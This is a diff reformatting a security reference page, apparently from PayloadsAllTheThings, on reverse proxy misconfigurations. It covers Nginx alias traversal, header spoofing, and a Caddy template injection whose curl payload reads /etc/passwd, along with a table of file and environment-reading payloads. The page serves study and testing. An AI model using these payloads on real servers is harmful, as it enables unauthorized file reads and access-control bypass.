@@ -1,99 +1,101 @@
 # Reverse Proxy Misconfigurations
 
-Source page: https://hexbrainai.com/payloads/Reverse%20Proxy%20Misconfigurations
+---
 
-## Overview
+> Kategori: **Network & Infrastructure** · Total Bab: **9** · Sumber: https://hexbrainai.com/payloads/Reverse%20Proxy%20Misconfigurations
+
+---
+
+## 1. Overview
 
 > A reverse proxy is a server that sits between clients and backend servers, forwarding client requests to the appropriate server while hiding the backend infrastructure and often providing load balancing or caching. Misconfigurations in a reverse proxy, such as improper access controls, lack of input sanitization in proxy_pass directives, or trusting client-provided headers like X-Forwarded-For, can lead to vulnerabilities like unauthorized access, directory traversal, or exposure of internal resources.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#reverse-proxy-misconfigurations
 
-## Tools
+---
 
-- yandex/gixy - Nginx configuration static analyzer.
-- MegaManSec/Gixy-Next - Actively maintained Python3 fork of gixy.
-- shiblisec/Kyubi - A tool to discover Nginx alias traversal misconfiguration.
-- laluka/bypass-url-parser - Tool that tests MANY url bypasses to reach a 40X protected page. ps1 3 lines Copy 1 2 3 bypass-url-parser -u "http://127.0.0.1/juicy_403_endpoint/" -s 8.8.8.8 -d bypass-url-parser -u /path/urls -t 30 -T 5 -H "Cookie: me_iz=admin" -H "User-agent: test" bypass-url-parser -R /path/request_file --request-tls -m "mid_paths, end_paths"
+## 2. Tools
 
-Sources:
+- [yandex/gixy](https://github.com/yandex/gixy) - Nginx configuration static analyzer.
+- [MegaManSec/Gixy-Next](https://github.com/MegaManSec/Gixy-Next) - Actively maintained Python3 fork of gixy.
+- [shiblisec/Kyubi](https://github.com/shiblisec/Kyubi) - A tool to discover Nginx alias traversal misconfiguration.
+- [laluka/bypass-url-parser](https://github.com/laluka/bypass-url-parser) - Tool that tests MANY url bypasses to reach a 40X protected page.
+  ```shell
+  bypass-url-parser -u "http://127.0.0.1/juicy_403_endpoint/" -s 8.8.8.8 -d
+  bypass-url-parser -u /path/urls -t 30 -T 5 -H "Cookie: me_iz=admin" -H "User-agent: test"
+  bypass-url-parser -R /path/request_file --request-tls -m "mid_paths, end_paths"
+  ```
+
+**Referensi:**
 - https://github.com/yandex/gixy
 - https://github.com/MegaManSec/Gixy-Next
 - https://github.com/shiblisec/Kyubi
 - https://github.com/laluka/bypass-url-parser
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#tools
 
-## Methodology > HTTP Headers
+---
 
-Since headers like
-X-Forwarded-For
-,
-X-Real-IP
-, and
-True-Client-IP
-are just regular HTTP headers, a client can set or override them if it can control part of the traffic path—especially when directly connecting to the application server, or when reverse proxies are not properly filtering or validating these headers.
+## 3. Methodology > HTTP Headers
 
-Sources:
+Since headers like `X-Forwarded-For`, `X-Real-IP`, and `True-Client-IP` are just regular HTTP headers, a client can set or override them if it can control part of the traffic path—especially when directly connecting to the application server, or when reverse proxies are not properly filtering or validating these headers.
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#http-headers
 
-## Methodology > HTTP Headers > X-Forwarded-For
+---
 
-X-Forwarded-For
-is an HTTP header used to identify the originating IP address of a client connecting to a web server through an HTTP proxy or a load balancer.
+## 4. Methodology > HTTP Headers > X-Forwarded-For
+
+`X-Forwarded-For` is an HTTP header used to identify the originating IP address of a client connecting to a web server through an HTTP proxy or a load balancer.
 
 When a client makes a request through a proxy or load balancer, that proxy adds an X-Forwarded-For header containing the client’s real IP address.
 
 If there are multiple proxies (a request passes through several), each proxy adds the address from which it received the request to the header, comma-separated.
 
-ps1
-Copy
-
-```
+```shell
 X-Forwarded-For: 2.21.213.225, 104.16.148.244, 184.25.37.3
 ```
 
 Nginx can override the header with the client's real IP address.
 
-ps1
-Copy
-
-```
+```shell
 proxy_set_header X-Forwarded-For $remote_addr;
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#x-forwarded-for
 
-## Methodology > HTTP Headers > X-Real-IP
+---
 
-X-Real-IP
-is another custom HTTP header, commonly used by Nginx and some other proxies, to forward the original client IP address. Rather than including a chain of IP addresses like X-Forwarded-For, X-Real-IP contains only a single IP: the address of the client connecting to the first proxy.
+## 5. Methodology > HTTP Headers > X-Real-IP
 
-Sources:
+`X-Real-IP` is another custom HTTP header, commonly used by Nginx and some other proxies, to forward the original client IP address. Rather than including a chain of IP addresses like X-Forwarded-For, X-Real-IP contains only a single IP: the address of the client connecting to the first proxy.
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#x-real-ip
 
-## Methodology > HTTP Headers > True-Client-IP
+---
 
-True-Client-IP
-is a header developed and standardized by some providers, particularly by Akamai, to pass the original client’s IP address through their infrastructure.
+## 6. Methodology > HTTP Headers > True-Client-IP
 
-Sources:
+`True-Client-IP` is a header developed and standardized by some providers, particularly by Akamai, to pass the original client’s IP address through their infrastructure.
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#true-client-ip
 
-## Methodology > Nginx > Off By Slash
+---
+
+## 7. Methodology > Nginx > Off By Slash
 
 Nginx matches incoming request URIs against the location blocks defined in your configuration.
 
-- location /app/ matches requests to /app/ , /app/foo , /app/bar/123 , etc.
-- location /app (no trailing slash) matches /app* (i.e., /application , /appfile , etc.),
+- `location /app/` matches requests to `/app/`, `/app/foo`, `/app/bar/123`, etc.
+- `location /app` (no trailing slash) matches `/app*` (i.e., `/application`, `/appfile`, etc.),
 
 This means in Nginx, the presence or absence of a slash in a location block changes the matching logic.
 
-ps1
-8 lines
-Copy
-
-```
+```shell
 server {
   location /app/ {
     # Handles /app/ and anything below, e.g., /app/foo
@@ -104,43 +106,24 @@ server {
 }
 ```
 
-Example of a vulnerable configuration: An attacker requesting
-/styles../secret.txt
-resolves to
-/path/styles/../secret.txt
+Example of a vulnerable configuration: An attacker requesting `/styles../secret.txt` resolves to `/path/styles/../secret.txt`
 
-ps1
-3 lines
-Copy
-
-```
+```shell
 location /styles {
   alias /path/css/;
 }
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#off-by-slash
 
-## Methodology > Nginx > Missing Root Location
+---
 
-The
-root /etc/nginx;
-directive sets the server's root directory for static files.
-The configuration doesn't have a root location
-/
-, it will be set globally set.
-A request to
-/nginx.conf
-would resolve to
-/etc/nginx/nginx.conf
-.
+## 8. Methodology > Nginx > Missing Root Location
 
-ps1
-8 lines
-Copy
+The `root /etc/nginx;` directive sets the server's root directory for static files. The configuration doesn't have a root location `/`, it will be set globally set. A request to `/nginx.conf` would resolve to `/etc/nginx/nginx.conf`.
 
-```
+```shell
 server {
   root /etc/nginx;
 
@@ -151,20 +134,16 @@ server {
 }
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#missing-root-location
 
-## Methodology > Caddy > Template Injection
+---
 
-The provided Caddy web server config uses the
-templates
-directive, which allows dynamic content rendering with Go templates.
+## 9. Methodology > Caddy > Template Injection
 
-ps1
-5 lines
-Copy
+The provided Caddy web server config uses the `templates` directive, which allows dynamic content rendering with Go templates.
 
-```
+```shell
 :80 {
     root * /
     templates
@@ -174,24 +153,13 @@ Copy
 
 This tells Caddy to process the response string as a template, and interpolate any variables (using Go template syntax) present in the referenced request header.
 
-In this curl request, the attacker supplied as
-Referer
-header a Go template expression:
-{{readFile "etc/passwd"}}
-.
+In this curl request, the attacker supplied as `Referer` header a Go template expression: `{{readFile "etc/passwd"}}`.
 
-ps1
-Copy
-
-```
+```shell
 curl -H 'Referer: {{readFile "etc/passwd"}}' http://localhost/
 ```
 
-ps1
-9 lines
-Copy
-
-```
+```http
 HTTP/1.1 200 OK
 Content-Length: 716
 Content-Type: text/plain; charset=utf-8
@@ -203,17 +171,13 @@ bin:x:1:1:bin:/bin:/sbin/nologin
 daemon:x:2:2:daemon:/sbin:/sbin/nologin
 ```
 
-Because Caddy is running the templates directive, it will evaluate anything in curly braces inside the context, including things from untrusted input. The
-readFile
-function is available in Caddy templates, so the attacker's input causes Caddy to actually read
-/etc/passwd
-and insert its content into the HTTP response.
+Because Caddy is running the templates directive, it will evaluate anything in curly braces inside the context, including things from untrusted input. The `readFile` function is available in Caddy templates, so the attacker's input causes Caddy to actually read `/etc/passwd` and insert its content into the HTTP response.
 
 | Payload | Description |
 | --- | --- |
-| {{env "VAR_NAME"}} | Get an environment variable |
-| {{listFiles "/"}} | List all files in a directory |
-| {{readFile "path/to/file"}} | Read a file |
+| `{{env "VAR_NAME"}}` | Get an environment variable |
+| `{{listFiles "/"}}` | List all files in a directory |
+| `{{readFile "path/to/file"}}` | Read a file |
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Reverse%20Proxy%20Misconfigurations/README.md#template-injection
